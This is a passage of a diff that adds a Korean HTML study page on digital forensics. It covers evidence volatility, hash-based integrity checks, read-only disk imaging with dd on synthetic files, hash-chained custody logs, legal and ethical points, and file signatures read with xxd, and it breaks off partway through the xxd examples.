@@ -1,0 +1,1910 @@
+<nav class="toc" aria-label="목차">
+  <div class="toc-title">COM's 디지털 포렌식 스터디</div>
+  <div class="progress"><div id="progress-bar"></div></div>
+  <div class="progress-label" id="progress-label">진도 0 / 8</div>
+  <ol>
+    <li><a href="#principles">1. 포렌식 원칙과 증거 무결성</a></li>
+    <li class="sub"><a href="#principles-order">휘발성 순서와 수집 계획</a></li>
+    <li class="sub"><a href="#principles-hash">해시로 무결성 증명하기</a></li>
+    <li class="sub"><a href="#principles-image">쓰기 방지와 디스크 이미징</a></li>
+    <li class="sub"><a href="#principles-custody">증거 보관 연속성과 법·윤리</a></li>
+    <li><a href="#signatures">2. 파일 시그니처와 카빙</a></li>
+    <li class="sub"><a href="#signatures-magic">매직 바이트 읽기</a></li>
+    <li class="sub"><a href="#signatures-xxd">xxd와 hexdump 출력 읽는 법</a></li>
+    <li class="sub"><a href="#signatures-disguise">확장자 위장 찾기</a></li>
+    <li class="sub"><a href="#signatures-carving">헤더·트레일러로 파일 카빙하기</a></li>
+    <li><a href="#metadata">3. 메타데이터: EXIF, 문서 속성, 압축 파일</a></li>
+    <li class="sub"><a href="#metadata-exif">EXIF와 GPS 좌표</a></li>
+    <li class="sub"><a href="#metadata-office">문서 속성(DOCX·PDF)</a></li>
+    <li class="sub"><a href="#metadata-zip">ZIP 구조와 압축 파일의 흔적</a></li>
+    <li class="sub"><a href="#metadata-limit">메타데이터의 한계와 위조</a></li>
+    <li><a href="#timeline">4. 파일 시스템과 타임라인</a></li>
+    <li class="sub"><a href="#timeline-mac">MACB 시간과 파일 시스템별 차이</a></li>
+    <li class="sub"><a href="#timeline-deleted">삭제된 파일은 어디에 남을까</a></li>
+    <li class="sub"><a href="#timeline-mactime">mactime 방식 타임라인 만들기</a></li>
+    <li class="sub"><a href="#timeline-stomp">타임스톰핑 의심하기</a></li>
+    <li><a href="#artifacts">5. OS와 브라우저 아티팩트</a></li>
+    <li class="sub"><a href="#artifacts-shell">셸 히스토리</a></li>
+    <li class="sub"><a href="#artifacts-browser">브라우저 방문 기록과 시간 변환</a></li>
+    <li class="sub"><a href="#artifacts-recent">최근 문서와 사용 흔적</a></li>
+    <li class="sub"><a href="#artifacts-windows">윈도 프리패치와 레지스트리 개념</a></li>
+    <li><a href="#memory">6. 메모리 포렌식 개념</a></li>
+    <li class="sub"><a href="#memory-why">왜 메모리를 보는가</a></li>
+    <li class="sub"><a href="#memory-vol3">Volatility 3 출력 읽기 (예시)</a></li>
+    <li class="sub"><a href="#memory-hunt">프로세스 트리로 수상한 점 찾기</a></li>
+    <li class="sub"><a href="#memory-limit">메모리 증거의 한계</a></li>
+    <li><a href="#network">7. 네트워크와 패킷 포렌식</a></li>
+    <li class="sub"><a href="#network-pcap">pcap 파일 구조</a></li>
+    <li class="sub"><a href="#network-stream">TCP 스트림 재조립</a></li>
+    <li class="sub"><a href="#network-extract">HTTP 본문에서 파일 꺼내기</a></li>
+    <li class="sub"><a href="#network-tls">암호화 트래픽과 DNS 단서</a></li>
+    <li><a href="#stego">8. 스테가노그래피</a></li>
+    <li class="sub"><a href="#stego-concept">숨기는 위치 분류</a></li>
+    <li class="sub"><a href="#stego-lsb">LSB 삽입과 추출</a></li>
+    <li class="sub"><a href="#stego-chunk">청크, 꼬리 데이터, 메타데이터</a></li>
+    <li class="sub"><a href="#stego-text">공백과 제로폭 문자</a></li>
+    <li class="sub"><a href="#stego-detect">검출 도구와 풀이 순서</a></li>
+  </ol>
+</nav>
+<div class="study-main">
+  <header class="hero">
+    <p class="cine-hud page-crumb">COM'S / 스터디 · FORENSICS</p>
+    <h1 class="page-title cine-lines"><span class="cine-m"><span>디지털 포렌식: 증거를 바꾸지 않고 읽는 법</span></span></h1>
+    <p>증거 무결성과 해시에서 시작해 파일 시그니처·카빙, 메타데이터, 파일 시스템 타임라인, OS·브라우저 아티팩트, 메모리, 패킷, 스테가노그래피까지 직접 만든 합성 자료로 따라가는 입문 자료입니다. 출력은 이 환경에서 실제로 실행한 결과이고, 메모리 장은 예시 출력임을 따로 표시합니다.</p>
+    <div class="chips"><span class="chip">무결성·해시</span><span class="chip">시그니처·메타데이터</span><span class="chip">타임라인·아티팩트</span><span class="chip">메모리·패킷·스테가노그래피</span></div>
+  </header>
+  <section class="part" id="principles" data-part="principles">
+    <h2>1. 포렌식 원칙과 증거 무결성</h2>
+    <p class="lead">디지털 포렌식은 "무슨 일이 있었는지"를 <b>나중에 다른 사람이 같은 방법으로 확인할 수 있게</b> 남기는 일입니다. 결론보다 먼저, 증거를 바꾸지 않았다는 사실을 증명할 수 있어야 합니다.</p>
+    <p>침해 사고, 내부 유출, 악성코드, CTF 포렌식 문제까지 출발점은 같습니다. 디지털 증거는 <b>복사하기 쉽고 바뀌기도 쉽습니다</b>. 파일을 열기만 해도 접근 시각이 바뀌고, 전원을 끄면 메모리가 사라지고, 재부팅하면 임시 파일이 지워집니다. 그래서 포렌식 절차의 대부분은 분석 기술이 아니라 <b>수집과 보존의 규칙</b>입니다. 이 페이지의 모든 파일과 이름은 직접 만든 합성 자료입니다.</p>
+    <div class="warn"><b>내 것이 아닌 기기·계정은 분석하지 않습니다</b>다른 사람의 컴퓨터, 휴대폰, 계정, 서버를 허가 없이 복사하거나 들여다보는 일은 법적 문제가 됩니다. 이 스터디의 실습은 <b>내가 만든 파일, 허가받은 교육 환경, CTF 문제</b> 안에서만 합니다.</div>
+
+    <h3 id="principles-order"><span class="num">1-1</span>휘발성 순서와 수집 계획</h3>
+    <p>수집할 수 있는 증거는 여러 곳에 흩어져 있고, 사라지는 속도가 서로 다릅니다. 인터넷 표준 문서 RFC 3227(증거 수집·보관 지침)은 <b>더 빨리 사라지는 것부터</b> 모으라고 권고합니다. 이를 <b>휘발성 순서(order of volatility)</b>라고 합니다.</p>
+    <div class="table-wrap"><table class="ref">
+      <tr><th>순서</th><th>증거</th><th>사라지는 때</th><th>예</th></tr>
+      <tr><td>1</td><td>CPU 레지스터, 캐시</td><td>수 나노초~밀리초</td><td>(실무에서는 거의 수집 불가)</td></tr>
+      <tr><td>2</td><td>메모리, 라우팅·ARP 표, 프로세스 표, 네트워크 연결</td><td>전원 차단·재부팅</td><td>RAM 덤프, <code>netstat</code> 결과</td></tr>
+      <tr><td>3</td><td>임시 파일 시스템</td><td>재부팅</td><td><code>/tmp</code>, 스왑</td></tr>
+      <tr><td>4</td><td>디스크</td><td>덮어쓰기·삭제</td><td>디스크 이미지</td></tr>
+      <tr><td>5</td><td>원격 로그·모니터링 자료</td><td>보관 주기(일~월)</td><td>방화벽·서버 로그</td></tr>
+      <tr><td>6</td><td>물리 구성, 네트워크 구성도</td><td>거의 변하지 않음</td><td>배선, 장비 사진</td></tr>
+      <tr><td>7</td><td>보관 매체</td><td>수년</td><td>백업 테이프, USB</td></tr>
+    </table></div>
+    <p>수집을 시작하기 전에는 <b>수집 계획</b>을 적습니다. 무엇을 누가 언제 어떤 도구로 모을지, 도구가 시스템에 남길 흔적은 무엇인지 미리 정리합니다. 전원이 켜진 컴퓨터에서 도구를 실행하면 그 자체가 메모리와 로그를 바꿉니다. 그래서 <b>"바뀌는 것을 완전히 막을 수는 없으니, 무엇이 어떻게 바뀌었는지 기록한다"</b>가 현실적인 원칙입니다.</p>
+    <div class="note"><b>전원을 꺼야 할까, 켜 둬야 할까</b>정답은 사건마다 다릅니다. 전원이 켜진 채라면 메모리와 네트워크 연결이 남아 있지만, 끄면 디스크 암호화 키가 메모리에서 사라져 이후 분석이 불가능해질 수도 있습니다. 반대로 켜 둔 기기는 원격에서 지워질 위험이 있습니다. 판단 근거와 시각을 반드시 기록합니다.</div>
+
+    <h3 id="principles-hash"><span class="num">1-2</span>해시로 무결성 증명하기</h3>
+    <p>해시 함수는 어떤 크기의 입력이든 고정 길이 지문으로 바꿉니다. 같은 바이트면 언제나 같은 값이고, 한 비트만 달라져도 값이 전혀 다르게 나옵니다. 포렌식에서는 수집 직후 <b>원본의 해시를 계산해 기록</b>하고, 사본을 만들 때마다 해시가 같은지 확인합니다.</p>
+<pre class="code" data-run="false">$ printf '가상 실습 기록\n' &gt; a.txt
+$ cp a.txt b.txt
+$ printf '가상 실습 기록!\n' &gt; c.txt
+$ shasum -a 256 a.txt b.txt c.txt
+$ md5 -r a.txt b.txt c.txt
+$ : &gt; empty.bin
+$ shasum -a 256 empty.bin</pre>
+<pre class="output" data-run="false">929e2955e46060fc9e2868b04e837e77a6603685b9bf9c711a08f12aabc01084  a.txt
+929e2955e46060fc9e2868b04e837e77a6603685b9bf9c711a08f12aabc01084  b.txt
+6a02879b95ea6fd9af466cf21d0c76cea735efc8f65518e39c4f01113dcf0532  c.txt
+b4a3706f85e4e05aa432fc1fba2c1e52 a.txt
+b4a3706f85e4e05aa432fc1fba2c1e52 b.txt
+f6285d91b16cac8c33124ecc4a3303e2 c.txt
+e3b0c44298fc1c149afbf4c8996fb92427ae41e4649b934ca495991b7852b855  empty.bin</pre>
+    <p>a.txt와 b.txt는 같은 값이고, 느낌표 하나가 붙은 c.txt는 전혀 다릅니다. 내용이 0바이트인 빈 파일도 해시를 가집니다. 빈 입력의 SHA-256은 항상 <code>e3b0c442…b855</code>로 시작하고, MD5는 <code>d41d8cd98f00b204e9800998ecf8427e</code>입니다. 이 값이 보이면 "비어 있는 파일의 해시"라고 바로 알아볼 수 있습니다. (macOS의 <code>md5 -r</code>는 리눅스의 <code>md5sum</code>과 같은 형식으로 출력합니다. 리눅스에서는 <code>sha256sum</code>을 씁니다.)</p>
+    <p>파일이 크면 한 번에 읽지 않고 조각으로 나눠 해시를 쌓아 갑니다. 같은 일을 파이썬으로 하면 이렇습니다.</p>
+<pre class="code"><span class="k">import</span> hashlib
+<span class="k">import</span> io
+
+data = <span class="p">bytes</span>(<span class="p">range</span>(<span class="num">256</span>)) * <span class="num">4096</span>          <span class="c"># 1 MiB짜리 가상 증거</span>
+
+
+<span class="k">def</span> digest(stream, chunk=<span class="num">64</span> * <span class="num">1024</span>):
+    <span class="s">"""큰 파일도 조각(chunk)으로 읽어 MD5와 SHA-256을 한 번에 계산한다."""</span>
+    md5, sha = hashlib.md5(), hashlib.sha256()
+    <span class="k">while</span> block := stream.read(chunk):
+        md5.update(block)
+        sha.update(block)
+    <span class="k">return</span> md5.hexdigest(), sha.hexdigest()
+
+
+orig = digest(io.BytesIO(data))
+copy = digest(io.BytesIO(<span class="p">bytes</span>(data)))
+flipped = <span class="p">bytearray</span>(data)
+flipped[<span class="num">500_000</span>] ^= <span class="num">0x01</span>                  <span class="c"># 딱 1비트만 뒤집는다</span>
+bad = digest(io.BytesIO(<span class="p">bytes</span>(flipped)))
+
+<span class="p">print</span>(<span class="s">"원본   SHA-256"</span>, orig[<span class="num">1</span>][:<span class="num">24</span>], <span class="s">"MD5"</span>, orig[<span class="num">0</span>][:<span class="num">12</span>])
+<span class="p">print</span>(<span class="s">"복사본 SHA-256"</span>, copy[<span class="num">1</span>][:<span class="num">24</span>], <span class="s">"MD5"</span>, copy[<span class="num">0</span>][:<span class="num">12</span>])
+<span class="p">print</span>(<span class="s">"변조본 SHA-256"</span>, bad[<span class="num">1</span>][:<span class="num">24</span>], <span class="s">"MD5"</span>, bad[<span class="num">0</span>][:<span class="num">12</span>])
+<span class="p">print</span>(<span class="s">"원본 == 복사본:"</span>, orig == copy)
+diff = <span class="p">bin</span>(<span class="p">int</span>(orig[<span class="num">1</span>], <span class="num">16</span>) ^ <span class="p">int</span>(bad[<span class="num">1</span>], <span class="num">16</span>)).count(<span class="s">"1"</span>)
+<span class="p">print</span>(<span class="s">f"1비트 변조로 SHA-256이 달라진 비트: {diff} / 256"</span>)</pre>
+<pre class="output" data-run="false">원본   SHA-256 fbbab289f7f94b25736c58be MD5 c35cc7d8d917
+복사본 SHA-256 fbbab289f7f94b25736c58be MD5 c35cc7d8d917
+변조본 SHA-256 4d77a3963d60b9941d42a7b4 MD5 3b7b3c6dff33
+원본 == 복사본: True
+1비트 변조로 SHA-256이 달라진 비트: 139 / 256</pre>
+    <p>"1비트만 바꿨는데 SHA-256의 약 절반(128비트 안팎)이 달라지는" 성질을 <b>눈사태 효과(avalanche effect)</b>라고 부릅니다. 해시 값이 조금 비슷해 보여도 파일은 전혀 다르다는 뜻이므로, 해시는 앞부분만 눈으로 비교하지 말고 <b>전체를 도구로 비교</b>합니다.</p>
+    <div class="table-wrap"><table class="ref">
+      <tr><th>알고리즘</th><th>길이</th><th>알려진 상태</th><th>포렌식에서의 쓰임</th></tr>
+      <tr><td>MD5</td><td>128비트(16진수 32자)</td><td>2004년에 충돌 쌍이 만들어졌고 지금은 노트북으로도 만든다</td><td>오래된 도구·데이터베이스와 맞출 때 병기</td></tr>
+      <tr><td>SHA-1</td><td>160비트(40자)</td><td>2017년에 실제 충돌이 공개됨(SHAttered)</td><td>예전 기록과 맞출 때 병기</td></tr>
+      <tr><td>SHA-256</td><td>256비트(64자)</td><td>알려진 충돌 없음</td><td>새로 기록하는 증거 해시의 기본값</td></tr>
+    </table></div>
+    <div class="warn"><b>충돌이 있다는 것의 의미</b>충돌(collision)은 "내용이 다른데 해시가 같은 두 파일"입니다. MD5·SHA-1은 공격자가 이런 쌍을 일부러 만들 수 있어서, 악의적 조작이 문제인 증거에는 부족합니다. 단, 이미 가진 파일과 같은 해시의 <b>다른</b> 파일을 만드는 것(원상 공격)은 아직 현실적이지 않습니다. 그래서 오래된 MD5 기록은 "사고로 인한 훼손 확인"에는 쓸 수 있지만, 새 증거는 SHA-256으로 기록하는 것이 기본입니다.</div>
+    <div class="tip"><b>해시가 말해 주는 것과 못 하는 것</b>해시는 "이 바이트가 그 바이트와 같은가"만 답합니다. 누가 언제 만들고 바꿨는지, 처음부터 위조된 파일인지는 알 수 없습니다. 또 해시 값을 증거 파일과 같은 곳에 두면 공격자가 함께 바꿀 수 있으니, <b>해시는 다른 매체나 공식 기록</b>에 따로 둡니다.</div>
+
+    <h3 id="principles-image"><span class="num">1-3</span>쓰기 방지와 디스크 이미징</h3>
+    <p>디스크를 분석할 때는 원본 장치를 직접 열지 않고, 먼저 <b>비트 단위로 똑같은 복사본(이미지)</b>을 만든 뒤 그 이미지로 작업합니다. 파일 단위 복사(<code>cp</code>)와는 다릅니다. 이미지는 삭제된 파일 조각, 파일 사이의 빈 공간(슬랙), 파티션 표까지 모두 담습니다.</p>
+    <p>이미징 중에 원본을 실수로 바꾸지 않도록 <b>쓰기 방지(write protection)</b>를 겁니다.</p>
+    <div class="table-wrap"><table class="ref">
+      <tr><th>방법</th><th>설명</th><th>주의</th></tr>
+      <tr><td>하드웨어 쓰기 방지기</td><td>저장 장치와 PC 사이에 끼워 쓰기 명령을 막는 장비</td><td>가장 확실한 방법. 수집용 표준</td></tr>
+      <tr><td>소프트웨어 읽기 전용</td><td>리눅스 <code>blockdev --setro</code>, <code>mount -o ro,noload</code>; macOS <code>hdiutil attach -readonly -nomount</code></td><td>운영체제가 몰래 쓰는 일이 없는지 확인해야 함. ext4는 <code>noload</code>를 줘야 저널을 재생(쓰기)하지 않음</td></tr>
+      <tr><td>읽기 전용 스위치</td><td>SD 카드·일부 USB의 물리 스위치</td><td>스위치를 못 믿는 매체도 있음</td></tr>
+    </table></div>
+    <p>이미지는 보통 <code>dd</code>나 <code>dcfldd</code>, <code>ewfacquire</code>(E01 형식), FTK Imager로 만듭니다. 아래는 실제 장치 대신 6만 5536바이트짜리 가짜 "USB"(<code>usb.raw</code>)를 만들어 <code>dd</code> 이미징을 해 본 결과입니다. 실제 장치에서는 <code>if=/dev/…</code>에 장치 파일을 넣고, <b>출력 파일을 원본이 아닌 다른 디스크에</b> 둡니다.</p>
+<pre class="code" data-run="false">$ yes 'COMS-SYNTH-SECTOR' | head -c 65536 &gt; usb.raw
+$ dd if=usb.raw of=usb.dd bs=4096 conv=noerror,sync 2&gt;&amp;1 | head -n 2
+$ shasum -a 256 usb.raw usb.dd
+$ wc -c usb.raw usb.dd</pre>
+<pre class="output" data-run="false">16+0 records in
+16+0 records out
+f8ba9eaee2be6eaa0bf796c1b2bb90393d29a429fe073af06df3baf31e608baf  usb.raw
+f8ba9eaee2be6eaa0bf796c1b2bb90393d29a429fe073af06df3baf31e608baf  usb.dd
+   65536 usb.raw
+   65536 usb.dd
+  131072 total</pre>
+    <p><code>conv=noerror,sync</code>는 읽기 오류가 나도 멈추지 않고 그 자리를 0으로 채워 넘어가는 옵션이라 불량 섹터가 있는 매체에서 쓰입니다. 이미징 뒤에는 <b>원본과 이미지의 해시가 같은지</b> 확인하고 두 값을 모두 기록합니다. 위에서 두 SHA-256이 같다면 이미지가 원본과 바이트 단위로 같다는 뜻입니다.</p>
+    <div class="note"><b>실수하기 쉬운 부분</b><code>dd</code>는 <code>if</code>(입력)와 <code>of</code>(출력)를 바꿔 쓰면 원본을 덮어씁니다. 그래서 이름이 "disk destroyer"라는 농담이 있습니다. 장치 이름(<code>/dev/disk2</code> 등)을 두 번 확인하고, 실습은 파일로 만든 가짜 이미지에서만 합니다.</div>
+
+    <h3 id="principles-custody"><span class="num">1-4</span>증거 보관 연속성과 법·윤리</h3>
+    <p><b>증거 보관 연속성(chain of custody)</b>은 증거가 수집된 순간부터 지금까지 <b>누가, 언제, 무엇을, 왜</b> 다뤘는지를 끊김 없이 적은 기록입니다. 기록 한 줄이 비면 "그 사이에 바뀌지 않았다"는 주장이 약해집니다. 위·변조를 막기 위해 앞 기록의 해시를 다음 기록에 포함하는 <b>해시 체인</b> 방식도 쓸 수 있습니다. 블록체인의 기본 아이디어와 같습니다.</p>
+<pre class="code"><span class="k">import</span> hashlib
+<span class="k">import</span> json
+
+log = []
+
+
+<span class="k">def</span> add(t, who, action, target):
+    prev = log[-<span class="num">1</span>][<span class="s">"h"</span>] <span class="k">if</span> log <span class="k">else</span> <span class="s">"0"</span> * <span class="num">64</span>          <span class="c"># 앞 항목의 해시를 이어 붙인다</span>
+    entry = {<span class="s">"t"</span>: t, <span class="s">"who"</span>: who, <span class="s">"action"</span>: action, <span class="s">"target"</span>: target, <span class="s">"prev"</span>: prev}
+    entry[<span class="s">"h"</span>] = hashlib.sha256(
+        json.dumps(entry, sort_keys=<span class="k">True</span>, ensure_ascii=<span class="k">False</span>).encode()
+    ).hexdigest()
+    log.append(entry)
+
+
+<span class="k">def</span> verify():
+    prev = <span class="s">"0"</span> * <span class="num">64</span>
+    <span class="k">for</span> i, e <span class="k">in</span> <span class="p">enumerate</span>(log):
+        body = {k: v <span class="k">for</span> k, v <span class="k">in</span> e.items() <span class="k">if</span> k != <span class="s">"h"</span>}
+        ok = body[<span class="s">"prev"</span>] == prev <span class="k">and</span> e[<span class="s">"h"</span>] == hashlib.sha256(
+            json.dumps(body, sort_keys=<span class="k">True</span>, ensure_ascii=<span class="k">False</span>).encode()
+        ).hexdigest()
+        <span class="k">if</span> <span class="k">not</span> ok:
+            <span class="k">return</span> <span class="s">f"{i}번 항목에서 끊김"</span>
+        prev = e[<span class="s">"h"</span>]
+    <span class="k">return</span> <span class="s">"OK"</span>
+
+
+add(<span class="s">"2026-03-14 10:20 KST"</span>, <span class="s">"서연"</span>, <span class="s">"수집"</span>, <span class="s">"access.log"</span>)
+add(<span class="s">"2026-03-14 10:22 KST"</span>, <span class="s">"서연"</span>, <span class="s">"해시 기록"</span>, <span class="s">"access.log"</span>)
+add(<span class="s">"2026-03-14 10:40 KST"</span>, <span class="s">"민준"</span>, <span class="s">"사본 생성"</span>, <span class="s">"access.copy.log"</span>)
+<span class="p">print</span>(<span class="s">"검증:"</span>, verify())
+
+log[<span class="num">1</span>][<span class="s">"action"</span>] = <span class="s">"해시 생략"</span>                       <span class="c"># 중간 기록 하나를 몰래 고친다</span>
+<span class="p">print</span>(<span class="s">"변조 후:"</span>, verify())</pre>
+<pre class="output" data-run="false">검증: OK
+변조 후: 1번 항목에서 끊김</pre>
+    <p>중간 항목이 바뀌면 이후 모든 해시가 어긋나서 어디서 끊겼는지 바로 보입니다. 실제 업무에서는 서명된 PDF, 봉인 스티커, 보관함 출입 기록이 같은 역할을 합니다. 기록에는 <b>시각과 시간대</b>(KST 또는 UTC)를 항상 같이 적습니다.</p>
+    <p>법과 윤리 쪽 기본기도 정리해 둡니다. (법률 자문이 아니라 학습용 요약입니다.)</p>
+    <ul>
+      <li><b>권한</b>: 소유자나 관리자의 서면 동의, 또는 법원 영장 같은 정당한 근거가 있어야 수집합니다. 허가 없이 남의 계정이나 시스템에 접근하면 정보통신망법 제48조(정보통신망 침해행위 금지) 등에 걸릴 수 있습니다.</li>
+      <li><b>적법 절차</b>: 위법한 방법으로 모은 증거는 재판에서 쓰지 못할 수 있습니다(형사소송법 제308조의2, 위법수집증거 배제). 분석 결과가 맞더라도 수집이 부적법하면 소용이 없습니다.</li>
+      <li><b>개인정보 최소화</b>: 사건과 상관없는 사적 파일은 열람·보관하지 않고, 우연히 본 개인정보는 보고서에 옮기지 않습니다(개인정보 보호법).</li>
+      <li><b>사실과 의견 구분</b>: 보고서에는 확인된 사실, 그로부터 세운 가설, 확인하지 못한 한계를 나눠 씁니다. 모르는 것을 아는 척하지 않습니다.</li>
+      <li><b>재현 가능성</b>: 같은 이미지에 같은 도구를 쓰면 다른 사람도 같은 결과를 얻어야 합니다. 도구 이름과 버전, 명령어를 남깁니다.</li>
+    </ul>
+    <p><b>자주 하는 실수</b></p>
+    <ul>
+      <li>원본 USB를 일단 내 PC에 꽂아 열어 본다 → 접근 시각이 바뀌고 자동 실행·인덱싱이 돌 수 있습니다. 쓰기 방지부터 겁니다.</li>
+      <li>해시를 이미징 <b>뒤에만</b> 계산한다 → 원본의 해시도 같이 있어야 이미지가 같은지 비교됩니다.</li>
+      <li>시간대 없이 시각만 적는다 → 9시간 차이(KST와 UTC)로 타임라인이 어긋납니다.</li>
+      <li>분석 중 만든 파일을 증거 폴더에 섞는다 → 원본과 산출물을 폴더로 분리합니다.</li>
+    </ul>
+    <p><a href="/study/ctf?category=FORENSICS">관련 CTF 포렌식 문제에서 가상 자료 분석하기</a></p>
+
+    <div class="quiz">
+      <h4>✅ 확인 문제</h4>
+      <details><summary>Q1. 전원이 켜진 PC에서 메모리와 디스크 이미지를 모두 모으려 합니다. 어느 쪽을 먼저 모을까요?</summary><span class="ans">메모리(휘발성이 높은 쪽)</span> — 휘발성 순서에 따라 빨리 사라지는 것부터 모읍니다. 전원을 끄거나 재부팅하면 메모리 내용이 사라집니다.</details>
+      <details><summary>Q2. 두 파일의 이름이 같고 크기도 같습니다. 같은 내용이라고 말할 수 있을까요?</summary><span class="ans">아니오. 해시(SHA-256)가 같을 때 같은 바이트라고 말할 수 있다</span> — 이름과 크기는 쉽게 맞출 수 있지만, 해시는 한 비트만 달라도 완전히 다릅니다.</details>
+      <details><summary>Q3. 새 증거의 해시를 기록할 때 MD5만 쓰면 어떤 점이 부족한가요?</summary><span class="ans">충돌 쌍을 일부러 만들 수 있어 악의적 조작을 배제하기 어렵다</span> — 새로 기록한다면 SHA-256을 기본으로 하고, 오래된 도구와 맞춰야 할 때만 MD5를 병기합니다.</details>
+      <details><summary>Q4. 증거 보관 연속성 기록에 꼭 들어가야 하는 항목 네 가지는?</summary><span class="ans">시각(시간대 포함), 행위자, 행위, 대상(해시)</span> — 중간이 비면 "그 사이에 바뀌지 않았다"를 입증하기 어렵습니다.</details>
+    </div>
+    <div class="tip"><b>🧩 1장 미니 과제</b>직접 만든 텍스트 파일 세 개(원본, 완전한 복사본, 한 글자만 바꾼 파일)를 준비해 <code>shasum -a 256</code>으로 해시를 계산하고 <code>SHA256SUMS</code>로 저장하세요. 한 파일을 바꿔 <code>shasum -a 256 -c SHA256SUMS</code>가 <code>FAILED</code>를 내게 한 뒤, 증거 보관 기록표(시각·행위자·행위·해시 앞 12자리)를 5행으로 쓰세요. 이어서 <a href="/study/ctf?category=FORENSICS">FORENSICS 분야의 CTF 문제</a> 하나를 골라 첨부 파일의 SHA-256을 먼저 기록하고 풀기 시작합니다.</div>
+    <label class="done-check"><input type="checkbox" data-done="principles"> 1장 완료</label>
+  </section>
+  <section class="part" id="signatures" data-part="signatures">
+    <h2>2. 파일 시그니처와 카빙</h2>
+    <p class="lead">파일 이름과 확장자는 누구나 바꿀 수 있는 꼬리표입니다. 포렌식에서는 이름보다 <b>파일 안쪽의 바이트</b>를 믿고, 파일 시스템이 사라진 자리에서도 시그니처로 파일을 되살립니다.</p>
+    <p>운영체제는 확장자를 보고 "이 파일은 어떤 프로그램으로 열까"를 정하지만, 파일 형식을 정의하는 것은 내용입니다. 대부분의 형식은 맨 앞에 <b>매직 바이트(magic bytes, 파일 시그니처)</b>라는 고정된 값을 둡니다. 이 장에서는 시그니처를 읽는 법, 이름이 거짓말을 할 때 알아채는 법, 파일 시스템 없이 디스크 덩어리에서 파일을 잘라 내는 <b>카빙(carving)</b>을 다룹니다.</p>
+
+    <h3 id="signatures-magic"><span class="num">2-1</span>매직 바이트 읽기</h3>
+    <p>자주 만나는 시그니처를 표로 정리합니다. 16진수(hex) 값이고, 오프셋(위치)이 0이면 파일의 첫 바이트부터입니다.</p>
+    <div class="table-wrap"><table class="ref">
+      <tr><th>형식</th><th>시그니처(16진수)</th><th>ASCII로 보면</th><th>끝(트레일러)</th></tr>
+      <tr><td>PNG</td><td><code>89 50 4E 47 0D 0A 1A 0A</code></td><td><code>.PNG....</code></td><td><code>49 45 4E 44 AE 42 60 82</code> (IEND 청크 + CRC)</td></tr>
+      <tr><td>JPEG</td><td><code>FF D8 FF</code> (뒤에 <code>E0</code> JFIF 또는 <code>E1</code> Exif)</td><td>출력 불가 + <code>JFIF</code>/<code>Exif</code></td><td><code>FF D9</code></td></tr>
+      <tr><td>GIF</td><td><code>47 49 46 38 37 61</code> 또는 <code>…39 61</code></td><td><code>GIF87a</code> / <code>GIF89a</code></td><td><code>3B</code></td></tr>
+      <tr><td>PDF</td><td><code>25 50 44 46 2D</code></td><td><code>%PDF-</code></td><td><code>%%EOF</code></td></tr>
+      <tr><td>ZIP (docx·xlsx·pptx·jar·apk 포함)</td><td><code>50 4B 03 04</code></td><td><code>PK..</code></td><td>끝 중앙 디렉터리 <code>50 4B 05 06</code></td></tr>
+      <tr><td>GZIP</td><td><code>1F 8B 08</code></td><td>(출력 불가)</td><td>(없음, 끝에 CRC32+크기)</td></tr>
+      <tr><td>7-Zip</td><td><code>37 7A BC AF 27 1C</code></td><td><code>7z....</code></td><td>-</td></tr>
+      <tr><td>RAR</td><td><code>52 61 72 21 1A 07 00</code>(v4), <code>…07 01 00</code>(v5)</td><td><code>Rar!...</code></td><td>-</td></tr>
+      <tr><td>ELF (리눅스 실행 파일)</td><td><code>7F 45 4C 46</code></td><td><code>.ELF</code></td><td>-</td></tr>
+      <tr><td>PE (윈도 exe·dll)</td><td><code>4D 5A</code> (오프셋 0)</td><td><code>MZ</code></td><td>-</td></tr>
+      <tr><td>SQLite</td><td><code>53 51 4C 69 74 65 20 66 6F 72 6D 61 74 20 33 00</code></td><td><code>SQLite format 3.</code></td><td>-</td></tr>
+      <tr><td>OLE2 (구형 doc·xls·ppt)</td><td><code>D0 CF 11 E0 A1 B1 1A E1</code></td><td>(출력 불가)</td><td>-</td></tr>
+      <tr><td>pcap (리틀 엔디언)</td><td><code>D4 C3 B2 A1</code></td><td>(출력 불가)</td><td>-</td></tr>
+      <tr><td>MP4</td><td>오프셋 4에서 <code>66 74 79 70</code></td><td><code>ftyp</code></td><td>-</td></tr>
+      <tr><td>TAR</td><td>오프셋 257에서 <code>75 73 74 61 72</code></td><td><code>ustar</code></td><td>-</td></tr>
+    </table></div>
+    <p>JPEG의 <code>FF D8 FF</code>는 "SOI(이미지 시작) 마커와 다음 마커의 시작"이고, 그다음 바이트가 <code>E0</code>이면 JFIF, <code>E1</code>이면 Exif 정보를 담은 APP1입니다. PNG의 시그니처 8바이트에는 사연이 있습니다. <code>89</code>는 7비트로 줄이는 전송을 감지하고, <code>0D 0A</code>와 <code>1A</code>는 줄 바꿈 변환과 옛 DOS의 파일 끝 문자 때문에 깨졌는지 알아보기 위한 값입니다. 이런 형식의 흔적을 알면 "왜 이 숫자지?"가 덜 막막합니다.</p>
+    <div class="note"><b>ZIP 계열이 많은 이유</b><code>.docx</code>, <code>.xlsx</code>, <code>.pptx</code>, <code>.jar</code>, <code>.apk</code>, <code>.odt</code>는 이름만 다른 ZIP입니다. 시그니처가 <code>50 4B 03 04</code>라고 해서 곧바로 "ZIP 파일"이라고 결론 내지 말고, 내부 파일 이름(<code>word/</code>, <code>AndroidManifest.xml</code> 등)으로 종류를 구분합니다(3장).</div>
+
+    <h3 id="signatures-xxd"><span class="num">2-2</span>xxd와 hexdump 출력 읽는 법</h3>
+    <p>16진수 덤프는 세 칸으로 읽습니다. <b>왼쪽 오프셋(주소)</b>, <b>가운데 바이트</b>, <b>오른쪽 ASCII</b>(출력 못 하는 값은 <code>.</code>). 실제로 만든 합성 파일에서 확인합니다. 아래 <code>evidence_note.txt</code>는 이름만 텍스트입니다.</p>
+<pre class="code" data-run="false">$ xxd -l 32 evidence_note.txt
+$ hexdump -C -n 32 evidence_note.txt
+$ xxd -l 16 -g 1 budget.pdf
+$ xxd -l 4 -p minutes.docx
+$ xxd -l 16 History
+$ xxd -s 0x12 -l 16 photo.jpg</pre>
+<pre class="output" data-run="false">00000000: 8950 4e47 0d0a 1a0a 0000 000d 4948 4452  .PNG........IHDR
+00000010: 0000 0030 0000 0020 0802 0000 00db b66c  ...0... .......l
+00000000  89 50 4e 47 0d 0a 1a 0a  00 00 00 0d 49 48 44 52  |.PNG........IHDR|
+00000010  00 00 00 30 00 00 00 20  08 02 00 00 00 db b6 6c  |...0... .......l|
+00000020
